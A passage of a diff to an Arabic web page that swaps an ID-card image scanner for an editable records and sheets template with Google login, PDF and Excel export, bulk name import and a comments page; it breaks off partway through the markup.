@@ -1,789 +1,2572 @@
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>METHAQ SMART SCANNER PRO</title>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=1280, initial-scale=0.35, maximum-scale=3.0, user-scalable=yes">
+  <title>قالب الكشوفات والبيانات الرسمية</title>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/pdf.js/3.11.174/pdf.min.js"></script>
+  <script>
+    pdfjsLib.GlobalWorkerOptions.workerSrc = 'https://cdnjs.cloudflare.com/ajax/libs/pdf.js/3.11.174/pdf.worker.min.js';
+  </script>
+  <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
+  <link rel="manifest" href="manifest.webmanifest">
+  <meta name="theme-color" content="#00695c">
+  <link rel="apple-touch-icon" href="icon-192.png">
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;600;700;900&family=Tajawal:wght@300;400;500;700;900&family=Amiri:ital,wght@0,400;0,700;1,400&family=Changa:wght@300;400;500;600;700;800&family=El+Messiri:wght@400;500;600;700&family=Harmattan:wght@400;700&family=Lateef&family=Marhey:wght@400;500;600;700;900&family=Mirza:wght@400;500;600;700&family=Readex+Pro:wght@300;400;500;600;700&family=Reem+Kufi:wght@400;500;600;700&family=Rakkas&family=Scheherazade+New:wght@400;700&family=Aref+Ruqaa:wght@400;700&family=Katibeh&family=Lalezar&family=Lemonada:wght@400;500;600;700&family=Zain:wght@300;400;700;800;900&family=Baloo+Bhaijaan+2:wght@400;500;600;700;800&family=Almarai:wght@300;400;700;800&family=Alexandria:wght@300;400;500;600;700;800;900&family=IBM+Plex+Sans+Arabic:wght@300;400;500;600;700&family=Noto+Kufi+Arabic:wght@300;400;500;600;700;800;900&family=Noto+Naskh+Arabic:wght@400;500;600;700&family=Noto+Sans+Arabic:wght@300;400;500;600;700;800;900&family=Qahiri&family=Mada:wght@300;400;500;600;700;900&family=Vibes&family=Amiri+Quran&family=Athiti:wght@400;600&display=swap" rel="stylesheet">
+  <style>
+    @page {
+      size: A4 landscape;
+      margin: 6mm;
+    }
+    * {
+      box-sizing: border-box;
+    }
+    body {
+      font-family: 'Cairo', sans-serif;
+      margin: 0;
+      padding: 0;
+      color: #000;
+      direction: rtl;
+      background-color: #eef2f5;
+      min-width: 1200px;
+    }
+    body.site-locked .top-ticker,
+    body.site-locked .control-panel,
+    body.site-locked #pagesWrapper,
+    body.site-locked #commentsPageView {
+      display: none !important;
+    }
+    .top-ticker {
+      background: linear-gradient(135deg, #004d40, #00695c);
+      color: #ffffff;
+      padding: 8px 0;
+      font-size: 11pt;
+      font-weight: bold;
+      box-shadow: 0 2px 6px rgba(0,0,0,0.15);
+      position: sticky;
+      top: 0;
+      z-index: 1001;
+      overflow: hidden;
+      white-space: nowrap;
+    }
+    .top-ticker marquee {
+      width: 100%;
+    }
+    .control-panel {
+      text-align: center;
+      margin: 10px auto;
+      background: #ffffff;
+      padding: 10px 15px;
+      width: 96%;
+      max-width: 1380px;
+      border-radius: 8px;
+      box-shadow: 0 3px 10px rgba(0,0,0,0.15);
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: center;
+      align-items: center;
+      gap: 8px;
+      position: sticky;
+      top: 40px;
+      z-index: 1000;
+    }
+    .btn {
+      background: #00695c;
+      color: #fff;
+      border: none;
+      padding: 6px 12px;
+      font-size: 9pt;
+      font-weight: bold;
+      cursor: pointer;
+      border-radius: 4px;
+      transition: background 0.2s;
+      text-decoration: none;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 5px;
+    }
+    .btn:hover {
+      filter: brightness(0.9);
+    }
+    .btn-green { background: #2e7d32; }
+    .btn-blue { background: #1565c0; }
+    .btn-red { background: #c62828; }
+    .btn-amber { background: #d97706; color: #fff; }
+    .btn-whatsapp { background: #25d366; color: #fff; }
+    .btn-save { background: #7b1fa2; color: #fff; }
+    .btn-archive { background: #0277bd; color: #fff; }
+    .btn-purple { background: #6a1b9a; color: #fff; }
+    .btn-teal { background: #00838f; color: #fff; }
+    .btn-indigo { background: #3f51b5; color: #fff; }
+    .btn-excel { background: #1b5e20; color: #fff; }
+    .btn-mic-start { background: #2e7d32; color: #fff; }
+    .btn-mic-stop { background: #c62828; color: #fff; }
+    .btn-google {
+      background: #ffffff;
+      color: #1f1f1f;
+      border: 1px solid #dadce0;
+      box-shadow: 0 1px 3px rgba(0,0,0,0.12);
+      padding: 6px 14px;
+      font-weight: 800;
+    }
+    .btn-google:hover {
+      background: #f8f9fa;
+      filter: none;
+    }
+    .google-user-box {
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      background: #e8f5e9;
+      border: 1px solid #a5d6a7;
+      padding: 4px 10px;
+      border-radius: 6px;
+      font-size: 8.5pt;
+      font-weight: bold;
+      color: #1b5e20;
+    }
+    .google-user-avatar {
+      width: 24px;
+      height: 24px;
+      border-radius: 50%;
+      object-fit: cover;
+      border: 1px solid #2e7d32;
+    }
+    .mic-active-glow {
+      animation: pulse-mic 1.2s infinite;
+    }
+    @keyframes pulse-mic {
+      0% { transform: scale(1); filter: brightness(1); }
+      50% { transform: scale(1.06); filter: brightness(1.3); }
+      100% { transform: scale(1); filter: brightness(1); }
+    }
+    .control-group {
+      display: flex;
+      align-items: center;
+      gap: 5px;
+      background: #f0f0f0;
+      padding: 4px 8px;
+      border-radius: 4px;
+      font-size: 9pt;
+      font-weight: bold;
+    }
+    select, input[type="color"], input[type="text"] {
+      padding: 4px 6px;
+      border-radius: 4px;
+      border: 1px solid #ccc;
+      font-family: inherit;
+      font-weight: bold;
+      cursor: pointer;
+      font-size: 9pt;
+      height: 30px;
+      background: #fff;
+    }
+    input[type="color"] {
+      width: 32px;
+      padding: 0;
+      border: none;
+      background: none;
+    }
+    .search-input {
+      width: 180px;
+      cursor: text !important;
+    }
+    .sheet-container {
+      width: 297mm;
+      min-height: 198mm;
+      padding: 5mm 8mm;
+      margin: 15px auto;
+      background: #fff;
+      box-sizing: border-box;
+      box-shadow: 0 0 10px rgba(0,0,0,0.1);
+      position: relative;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+    }
+    .header-top {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      border-bottom: 2px solid #222;
+      padding-bottom: 2px;
+      margin-bottom: 4px;
+      font-size: 11pt;
+      font-weight: bold;
+      gap: 5px;
+    }
+    .editable-header, th[contenteditable="true"] {
+      border: 1px dashed transparent;
+      padding: 2px 5px;
+      border-radius: 3px;
+    }
+    .editable-header:hover, th[contenteditable="true"]:hover {
+      border-color: #00695c;
+      background: #f9f9f9;
+    }
+    .editable-header:focus, th[contenteditable="true"]:focus {
+      outline: 2px solid #00695c;
+      background: #fffde7;
+    }
+    .table-wrapper {
+      width: 100%;
+      overflow-x: auto;
+      margin-bottom: 5px;
+      flex-grow: 1;
+    }
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      text-align: center;
+      table-layout: fixed;
+    }
+    th, td {
+      border: 1px solid #333;
+      padding: 2px;
+      font-size: 9.5pt;
+      height: 26px;
+      overflow: hidden;
+    }
+    th {
+      background-color: #d1d8e0 !important;
+      -webkit-print-color-adjust: exact;
+      print-color-adjust: exact;
+      color: #111;
+      font-weight: bold;
+      cursor: pointer;
+    }
+    tr:nth-child(even) {
+      background-color: #f8f9fa !important;
+      -webkit-print-color-adjust: exact;
+      print-color-adjust: exact;
+    }
+    .table-input {
+      width: 100%;
+      height: 100%;
+      border: none;
+      background: transparent;
+      font-family: inherit;
+      font-size: 9.5pt;
+      font-weight: bold;
+      text-align: right;
+      direction: rtl;
+      unicode-bidi: plaintext;
+      padding: 0 4px;
+    }
+    .table-input:focus {
+      background-color: #fffde7;
+      outline: 2px solid #00695c;
+    }
+    .active-row {
+      background-color: #fff3e0 !important;
+    }
+    .phone-error, .table-input.phone-error, td.phone-error {
+      color: #c62828 !important;
+      background-color: #ffcdd2 !important;
+      text-decoration: line-through !important;
+      text-decoration-color: #c62828 !important;
+      text-decoration-thickness: 2px !important;
+      font-weight: 900 !important;
+    }
+    .footer-bottom {
+      display: flex;
+      justify-content: space-between;
+      font-size: 8.5pt;
+      color: #444;
+      border-top: 1px solid #888;
+      padding-top: 2px;
+      margin-top: auto;
+    }
+    .custom-modal {
+      display: none;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0,0,0,0.6);
+      z-index: 9999;
+      justify-content: center;
+      align-items: center;
+      padding: 12px;
+    }
+    .modal-content {
+      background: #fff;
+      width: 90%;
+      max-width: 650px;
+      border-radius: 8px;
+      padding: 20px;
+      display: flex;
+      flex-direction: column;
+      box-shadow: 0 5px 20px rgba(0,0,0,0.3);
+      max-height: 88vh;
+      overflow-y: auto;
+    }
+    .archive-item {
+      background: #f8f9fa;
+      border: 1px solid #ddd;
+      padding: 12px;
+      margin-bottom: 10px;
+      border-radius: 6px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 10px;
+      flex-wrap: wrap;
+    }
+    .archive-item-info {
+      font-size: 10pt;
+      font-weight: bold;
+      color: #333;
+    }
 
-<script src="https://cdnjs.cloudflare.com/ajax/libs/jspdf/2.5.1/jspdf.umd.min.js"></script>
+    #commentsPageView {
+      display: none;
+      width: 96%;
+      max-width: 1180px;
+      min-height: 82vh;
+      margin: 16px auto 35px auto;
+      background: #ffffff;
+      border-radius: 12px;
+      box-shadow: 0 4px 20px rgba(0,0,0,0.12);
+      padding: 22px 26px;
+    }
+    .comments-page-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 12px;
+      border-bottom: 2px solid #e4e6eb;
+      padding-bottom: 14px;
+      margin-bottom: 18px;
+      flex-wrap: wrap;
+    }
+    .comments-count-badge {
+      background: #e7f3ff;
+      color: #1877f2;
+      font-weight: 900;
+      font-size: 10.5pt;
+      padding: 5px 14px;
+      border-radius: 999px;
+    }
+    .comments-page-list {
+      min-height: 360px;
+      max-height: 62vh;
+      overflow-y: auto;
+      background: #ffffff;
+      padding: 6px 4px;
+      margin-bottom: 20px;
+    }
+    .fb-comment-row {
+      display: flex;
+      gap: 12px;
+      margin-bottom: 14px;
+      align-items: flex-start;
+    }
+    .fb-comment-bubble {
+      background: #f0f2f5;
+      border-radius: 16px;
+      padding: 10px 15px;
+      max-width: 92%;
+      flex-grow: 1;
+    }
+    .fb-comment-meta {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 8px;
+      margin-bottom: 4px;
+    }
+    .fb-delete-btn {
+      background: #ffebee;
+      border: 1px solid #ef9a9a;
+      color: #c62828;
+      font-family: inherit;
+      font-size: 8.5pt;
+      font-weight: bold;
+      cursor: pointer;
+      padding: 2px 8px;
+      border-radius: 6px;
+    }
+    .comment-composer-bottom {
+      background: #f0f2f5;
+      border: 1px solid #dadde1;
+      border-radius: 12px;
+      padding: 16px;
+    }
 
-<style>
-:root{
- --bg:#101827;--panel:#1c2940;--text:#fff;
- --muted:#aab6cc;--border:#34435d;--accent:#647eea;
-}
-body.light{
- color-scheme:light;
- --bg:#f1f4f9;--panel:#fff;--text:#172033;
- --muted:#657087;--border:#dce2ed;--accent:#365edb;
-}
-*{box-sizing:border-box}
-body{
- margin:0;background:var(--bg);color:var(--text);
- font-family:Tahoma,Arial,sans-serif;transition:.2s;
-}
-header{
- position:sticky;top:0;z-index:5;background:var(--panel);
- border-bottom:1px solid var(--border);padding:15px;
- display:flex;justify-content:space-between;align-items:center;
-}
-h1{font-size:17px;margin:0}
-main{max-width:850px;margin:auto;padding:14px}
-.card{
- background:var(--panel);border:1px solid var(--border);
- border-radius:17px;padding:16px;margin:14px 0;
-}
-h2{font-size:17px;margin:0 0 12px}
-p,.hint{font-size:13px;color:var(--muted);line-height:1.8}
-button,.upload{
- border:0;border-radius:11px;padding:12px 15px;
- background:var(--accent);color:white;font-weight:bold;
- font-size:14px;cursor:pointer;display:inline-block;
-}
-button:disabled{opacity:.5;cursor:not-allowed}
-.green{background:#16845c}
-.gray{background:#53627a}
-input[type=file]{display:none}
-.actions{display:flex;gap:8px;flex-wrap:wrap;margin-top:12px}
-.preview{
- display:block;width:100%;max-height:420px;
- object-fit:contain;background:#080e18;border-radius:12px;
- margin-top:12px;
-}
-.status{font-size:13px;color:#27b987;line-height:1.8;font-weight:bold;word-break:break-word}
-.status.warn{color:#f59e0b}
-.status.err{color:#ef4444}
-select{
- width:100%;padding:12px;border-radius:10px;
- background:var(--bg);color:var(--text);
- border:1px solid var(--border);
-}
-.choice{
- display:flex;gap:10px;align-items:flex-start;
- padding:12px;border:1px solid var(--border);
- border-radius:12px;margin:9px 0;cursor:pointer;
-}
-.choice input{margin-top:4px}
-footer{text-align:center;padding:25px;color:var(--muted)}
-footer a{color:var(--accent);text-decoration:none;font-weight:bold}
-canvas{max-width:100%;height:auto}
-</style>
+    @media print {
+      body {
+        background: #fff !important;
+        min-width: auto !important;
+        margin: 0 !important;
+        padding: 0 !important;
+      }
+      .top-ticker, .control-panel, .custom-modal, #commentsPageView {
+        display: none !important;
+      }
+      #pagesWrapper {
+        display: block !important;
+      }
+      .sheet-container {
+        display: block !important;
+        box-shadow: none !important;
+        margin: 0 !important;
+        width: 100% !important;
+        min-height: auto !important;
+        height: auto !important;
+        padding: 2mm 4mm !important;
+        page-break-after: always;
+        break-after: page;
+        page-break-inside: auto !important;
+        break-inside: auto !important;
+      }
+      .sheet-container:last-child {
+        page-break-after: auto;
+        break-after: auto;
+      }
+      .table-wrapper {
+        overflow: visible !important;
+        display: block !important;
+      }
+      table {
+        width: 100% !important;
+        page-break-inside: auto !important;
+      }
+      thead {
+        display: table-header-group !important;
+      }
+      tbody {
+        display: table-row-group !important;
+      }
+      tr {
+        page-break-inside: avoid !important;
+        break-inside: avoid !important;
+        height: auto !important;
+      }
+      th, td {
+        height: 22px !important;
+        padding: 2px 3px !important;
+        font-size: 9pt !important;
+      }
+      .table-input {
+        background: transparent !important;
+        border: none !important;
+        font-size: 9pt !important;
+        height: auto !important;
+      }
+      .footer-bottom {
+        margin-top: 6px !important;
+        page-break-inside: avoid !important;
+      }
+    }
+  </style>
 </head>
+<body class="site-locked">
 
-<body>
-<header>
- <h1>✦ METHAQ SMART SCANNER PRO</h1>
- <button onclick="theme()">☀️ / 🌙</button>
-</header>
+<div id="loginGateOverlay" style="position:fixed;inset:0;z-index:99999;background:linear-gradient(135deg,#004d40,#00695c);display:flex;align-items:center;justify-content:center;padding:20px;">
+  <div style="background:#fff;border-radius:14px;padding:32px 26px;max-width:380px;width:100%;box-shadow:0 10px 30px rgba(0,0,0,0.3);text-align:center;">
+    <div style="font-size:30pt;margin-bottom:8px;">🔒</div>
+    <h2 style="margin:0 0 8px;color:#00695c;font-size:14pt;">تسجيل الدخول مطلوب</h2>
+    <p style="font-size:10pt;color:#555;margin:0 0 20px;line-height:1.7;">
+      لاستخدام هذا الموقع يجب تسجيل الدخول أولاً بحساب جوجل، مثل باقي المواقع.
+    </p>
+    <button id="gateGoogleLoginBtn" type="button" onclick="signInWithGoogle()" style="width:100%;padding:12px;border:1px solid #ddd;border-radius:8px;background:#fff;color:#444;font-weight:bold;font-size:10.5pt;cursor:pointer;box-shadow:0 2px 6px rgba(0,0,0,0.12);display:flex;align-items:center;justify-content:center;gap:10px;">
+      <svg width="18" height="18" viewBox="0 0 48 48" aria-hidden="true">
+        <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+        <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+        <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+        <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+      </svg>
+      تسجيل الدخول بحساب Google
+    </button>
+    <p id="gateStatusMsg" style="font-size:8.5pt;color:#c62828;margin-top:12px;min-height:12px;"></p>
+  </div>
+</div>
 
-<main>
+<video id="videoElement" autoplay playsinline style="display:none; width:320px; height:240px;"></video>
+<canvas id="canvasElement" style="display:none;"></canvas>
 
-<section class="card">
- <h2>📷 حالة محرك القص</h2>
- <p class="status warn" id="engineStatus">⏳ جارٍ تحميل محرك معالجة الصور...</p>
- <p id="engineHint">عند الضغط على "قص تلقائياً" تظهر نقاط الزوايا الأربع مباشرة لتأكيدها أو تعديلها ثم الضغط على "التالي".</p>
-</section>
+<div class="top-ticker">
+  <marquee behavior="scroll" direction="right" scrollamount="5">
+    ✨ نظام إدارة السجلات والأرشيف الرسمي | دقة في التنظيم وسرعة في الإنجاز - تطوير : ميثاق محمد صالح حموده ✨
+  </marquee>
+</div>
 
-<section class="card">
- <h2>1 ـ الصورة الأمامية</h2>
- <div class="actions">
-  <label class="upload">📁 اختيار الأمامية
-   <input type="file" accept="image/*" id="frontFile">
-  </label>
-  <label class="upload" style="background:#16845c">📸 تصوير الأمامية
-   <input type="file" accept="image/*" capture="environment" id="frontCamera">
-  </label>
- </div>
- <img id="frontPreview" class="preview" hidden>
- <div class="actions">
-  <button id="frontCrop" onclick="scan('front')" disabled>✦ قص الأمامية تلقائياً</button>
-  <button class="gray" onclick="openCropEditor('front', null, false)">قص يدوي</button>
-  <button class="gray" onclick="resetSide('front')">إعادة الأصل</button>
- </div>
- <p id="frontStatus" class="status">لم يتم اختيار الصورة الأمامية.</p>
-</section>
+<div class="control-panel">
+  <!-- قسم تسجيل الدخول الحصري عبر حساب جوجل -->
+  <div id="googleAuthContainer">
+    <button id="googleLoginBtn" type="button" class="btn btn-google" onclick="signInWithGoogle()">
+      <svg width="16" height="16" viewBox="0 0 48 48" aria-hidden="true">
+        <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+        <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+        <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+        <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+      </svg>
+      <span>تسجيل الدخول بحساب جوجل</span>
+    </button>
+    <div id="googleUserInfo" class="google-user-box" style="display:none;">
+      <img id="googleUserAvatar" class="google-user-avatar" src="" alt="صورة الحساب" style="display:none;">
+      <span id="googleUserName"></span>
+      <button type="button" class="btn btn-red" style="padding:3px 8px;font-size:8pt;" onclick="signOutFromGoogle()">خروج</button>
+    </div>
+  </div>
 
-<section class="card">
- <h2>2 ـ الصورة الخلفية</h2>
- <div class="actions">
-  <label class="upload">📁 اختيار الخلفية
-   <input type="file" accept="image/*" id="backFile">
-  </label>
-  <label class="upload" style="background:#16845c">📸 تصوير الخلفية
-   <input type="file" accept="image/*" capture="environment" id="backCamera">
-  </label>
- </div>
- <img id="backPreview" class="preview" hidden>
- <div class="actions">
-  <button id="backCrop" onclick="scan('back')" disabled>✦ قص الخلفية تلقائياً</button>
-  <button class="gray" onclick="openCropEditor('back', null, false)">قص يدوي</button>
-  <button class="gray" onclick="resetSide('back')">إعادة الأصل</button>
- </div>
- <p id="backStatus" class="status">لم يتم اختيار الصورة الخلفية.</p>
-</section>
+  <button class="btn btn-green" onclick="onPdfButtonClicked()" style="font-size:10pt;">🖨️ طباعة / حفظ PDF</button>
+  <button class="btn btn-excel" onclick="onExcelButtonClicked()" title="تصدير وتحميل كافة البيانات كملف Excel (CSV)">📊 حفظ ملف Excel</button>
+  <button class="btn btn-blue" onclick="addNewPage()">➕ إضافة صفحة</button>
 
-<section class="card">
- <h2>3 ـ تحسين الصور</h2>
- <p>اختر الوجه المراد تعديله ثم اضبط الإضاءة والتباين.</p>
- <select id="enhanceSide">
-  <option value="front">الصورة الأمامية</option>
-  <option value="back">الصورة الخلفية</option>
- </select>
- <p>الإضاءة: <span id="bVal">0</span></p>
- <input id="brightness" type="range" min="-70" max="70" value="0" style="width:100%" oninput="$('bVal').textContent=this.value">
- <p>التباين: <span id="cVal">100</span>%</p>
- <input id="contrast" type="range" min="60" max="180" value="100" style="width:100%" oninput="$('cVal').textContent=this.value">
- <div class="actions">
-  <button onclick="enhance()">تطبيق التحسين</button>
-  <button class="green" onclick="autoDocEnhance()">تحسين مستند تلقائي (توضيح)</button>
-  <button class="gray" onclick="resetEnhance()">إلغاء التحسين</button>
- </div>
-</section>
+  <div class="control-group" style="background:#e8f5e9; border: 1px solid #2e7d32;">
+    <span>🎙️ الناطق الذكي:</span>
+    <button id="startMicBtn" class="btn btn-mic-start" onclick="startSpeechRecognition()">▶️ تشغيل</button>
+    <button id="stopMicBtn" class="btn btn-mic-stop" onclick="stopSpeechRecognition()" disabled>⏹️ إيقاف</button>
+  </div>
 
-<section class="card">
- <h2>4 ـ إعداد حفظ PDF</h2>
- <p>حدد طريقة ترتيب الوجه الأمامي والخلفي في الملف.</p>
+  <button class="btn btn-teal" onclick="openBulkImportModal()" title="إدخال قائمة طويلة من الأسماء دفعة واحدة وتوزيعها تلقائياً على الصفوف والصفحات">📥 إدخال جماعي للأسماء</button>
+  <button class="btn" style="background:#ad1457;color:#fff;" onclick="openSmartRecordModal()" title="الصق بيانات شخص واحد (كل حقل بسطر) وسيوزعها تلقائياً كل قيمة بعمودها المناسب، وينشئ عموداً جديداً تلقائياً عند الحاجة">🧠 لصق ذكي</button>
+  <button class="btn btn-indigo" onclick="openPdfModal()" title="رفع ملف PDF واستخراج نصوصه وأسمائه لتعبئتها في الجدول وتعديلها">📂 استخراج من PDF</button>
+  <button class="btn btn-save" onclick="onArchiveButtonClicked()" title="حفظ النسخة في الأرشيف المركزي">💾 حفظ في الأرشيف</button>
+  <button class="btn btn-archive" onclick="openArchiveModal()">📁 حافظة الأعمال (الأرشيف)</button>
+  <button class="btn" style="background:#1877f2;color:#fff;" onclick="openCommentsPage()" title="افتح صفحة التعليقات المستقلة">💬 التعليقات</button>
+  <button class="btn btn-purple" onclick="sortNamesAlphabetically()" title="ترتيب الأسماء تصاعدياً حسب الحروف الهجائية العربية">🔤 ترتيب هجائي</button>
+  <button class="btn btn-amber" onclick="cancelAlphabeticalSort()" title="إلغاء الترتيب الهجائي والعودة للترتيب الأصلي">↩️ إلغاء الترتيب</button>
+  <button class="btn btn-purple" onclick="checkPhoneNumbers()" style="background:#006064;" title="فحص أرقام الجوال والاتصال وتحديد الأرقام التي لا تساوي 9 أرقام بخط أحمر">📱 تدقيق الأرقام</button>
+  <button class="btn btn-amber" onclick="renumberAllRows()" title="ترقيم جميع الصفوف بشكل تسلسلي متتابع عبر كل الصفحات">🔢 ترقيم تسلسلي</button>
+  <button class="btn btn-red" onclick="resetAllData()" style="background:#b71c1c;">🗑️ مسح الكل</button>
 
- <label class="choice">
-  <input type="radio" name="pdfLayout" value="one" checked>
-  <span><b>صفحة واحدة</b><br>
-  <small>الأمامية في الأعلى والخلفية تحتها مع فراغ بسيط.</small></span>
- </label>
+  <div class="control-group" style="background:#e0f2f1;">
+    <span>🔍 بحث:</span>
+    <input type="text" id="tableSearchInput" class="search-input" placeholder="ابحث في الجداول..." oninput="filterTableRows()">
+  </div>
 
- <label class="choice">
-  <input type="radio" name="pdfLayout" value="two">
-  <span><b>صفحتان</b><br>
-  <small>الأمامية في الصفحة الأولى والخلفية في الصفحة الثانية.</small></span>
- </label>
+  <a href="https://wa.me/967784327056?text=مرحبا%20تواصلت%20بخصوص%20نظام%20السجلات" target="_blank" rel="noopener noreferrer" class="btn btn-whatsapp">💬 التواصل مع المطور</a>
 
- <button class="green" style="width:100%;margin-top:12px" onclick="savePDF()">
-  📄 حفظ PDF
- </button>
- <p id="pdfStatus" class="status"></p>
-</section>
+  <span style="border-left:1px solid #ccc;height:20px;margin:0 2px;"></span>
 
-<section class="card">
- <h2>5 ـ تنزيل الصور منفردة</h2>
- <div class="actions">
-  <button class="gray" onclick="downloadSide('front')">تنزيل الأمامية</button>
-  <button class="gray" onclick="downloadSide('back')">تنزيل الخلفية</button>
- </div>
-</section>
+  <div class="control-group">
+    <span>العمود:</span>
+    <button class="btn btn-amber" style="padding:3px 8px;font-size:8pt;" onclick="adjustActiveColWidth(-15)">➖ تضييق</button>
+    <button class="btn btn-amber" style="padding:3px 8px;font-size:8pt;" onclick="adjustActiveColWidth(15)">➕ توسيع</button>
+    <button class="btn btn-teal" style="padding:3px 8px;font-size:8pt;" onclick="autoFitAllColumns()">↔️ ضبط تلقائي</button>
+  </div>
 
-</main>
+  <button class="btn btn-green" onclick="addRowToActiveTable()">➕ إضافة صف</button>
+  <button class="btn btn-green" onclick="addColumnToActiveTable()">➕ إضافة عمود</button>
+  <button class="btn btn-red" onclick="deleteSelectedRow()">❌ حذف الصف</button>
+  <button class="btn btn-red" onclick="deleteSelectedColumn()">❌ حذف العمود</button>
+  <button class="btn btn-red" onclick="deleteActivePage()" style="background:#b71c1c;">🗑️ حذف الصفحة</button>
 
-<footer>
- <a href="https://wa.me/967784327056" target="_blank" rel="noopener">
- تطوير وبرمجة ميثاق محمد
- </a>
-</footer>
+  <div class="control-group">
+    <span>✨ الخطوط:</span>
+    <select id="fontSelector" onchange="changeFontFamily(this.value)">
+      <option value="'Cairo', sans-serif" selected>كايرو عريض جداً (Cairo 900)</option>
+      <option value="'Alexandria', sans-serif">الإسكندرية بارز (Alexandria ExtraBold)</option>
+      <option value="'Tajawal', sans-serif">تجوال أسود ثقيل (Tajawal Black)</option>
+      <option value="'Almarai', sans-serif">المراعي عريض جداً (Almarai ExtraBold)</option>
+      <option value="'Changa', sans-serif">شانجا ضخم وبارز (Changa ExtraBold)</option>
+      <option value="'Amiri', serif">أميري - عريض (Amiri Bold)</option>
+      <option value="'Tahoma', sans-serif">تاهوما (Tahoma)</option>
+      <option value="'Arial', sans-serif">أريال (Arial Bold)</option>
+    </select>
+  </div>
+
+  <div class="control-group">
+    <span>اللون العام:</span>
+    <input type="color" id="textColorPicker" value="#000000" onchange="changeTextColor(this.value)">
+  </div>
+</div>
+
+<!-- نافذة PDF -->
+<div id="pdfModal" class="custom-modal">
+  <div class="modal-content">
+    <div style="display:flex;justify-content:space-between;align-items:center;border-bottom:2px solid #3f51b5;padding-bottom:10px;margin-bottom:15px;gap:10px;">
+      <h3 style="margin:0;color:#3f51b5;">📂 رفع واستخراج البيانات من ملف PDF</h3>
+      <button class="btn btn-red" onclick="closePdfModal()">✖ إغلاق</button>
+    </div>
+    <p style="font-size:9pt;color:#555;margin-top:0;line-height:1.6;">اختر ملف PDF من جهازك. سيقوم النظام بقراءة كافة النصوص المستخرجة منه وتعبئتها في الجدول تلقائياً.</p>
+    <div style="margin:15px 0; border:2px dashed #b0bec5; padding:20px; text-align:center; border-radius:8px; background:#fafafa;">
+      <input type="file" id="pdfFileInput" accept=".pdf" style="font-size:10pt; cursor:pointer;" />
+    </div>
+    <div id="pdfStatusMsg" style="font-size:9pt; font-weight:bold; color:#1565c0; text-align:center; margin-bottom:10px;"></div>
+    <div style="display:flex;justify-content:flex-end;gap:10px;margin-top:10px;">
+      <button class="btn btn-indigo" onclick="processUploadedPdf()" style="padding:8px 20px;font-size:10pt;">⚙️ استخراج وإدراج في الجدول</button>
+    </div>
+  </div>
+</div>
+
+<!-- نافذة الإدخال الجماعي -->
+<div id="bulkImportModal" class="custom-modal">
+  <div class="modal-content">
+    <div style="display:flex;justify-content:space-between;align-items:center;border-bottom:2px solid #00838f;padding-bottom:10px;margin-bottom:15px;gap:10px;">
+      <h3 style="margin:0;color:#00838f;">📥 إدخال جماعي للأسماء</h3>
+      <button class="btn btn-red" onclick="closeBulkImportModal()">✖ إغلاق</button>
+    </div>
+    <p style="font-size:9pt;color:#555;margin-top:0;line-height:1.6;">قم بلصق قائمة الأسماء هنا (كل اسم في سطر مستقل) لتوزيعها تلقائياً.</p>
+    <textarea id="bulkNamesTextarea" rows="12" style="width:100%;padding:10px;border:1px solid #ccc;border-radius:6px;font-family:inherit;font-size:10pt;resize:vertical;direction:rtl;" placeholder="انسخ والصق القائمة هنا..."></textarea>
+    <div style="display:flex;justify-content:flex-end;gap:10px;margin-top:15px;">
+      <button class="btn btn-teal" onclick="processBulkImport()" style="padding:8px 20px;font-size:10pt;">🚀 توزيع وإدراج في الجدول</button>
+    </div>
+  </div>
+</div>
+
+<!-- صفحة التعليقات المستقلة الكاملة الواضحة -->
+<div id="commentsPageView">
+  <div class="comments-page-header">
+    <div style="display:flex;align-items:center;gap:12px;flex-wrap:wrap;">
+      <h2 style="margin:0;color:#1c1e21;font-size:15pt;">💬 صفحة التعليقات</h2>
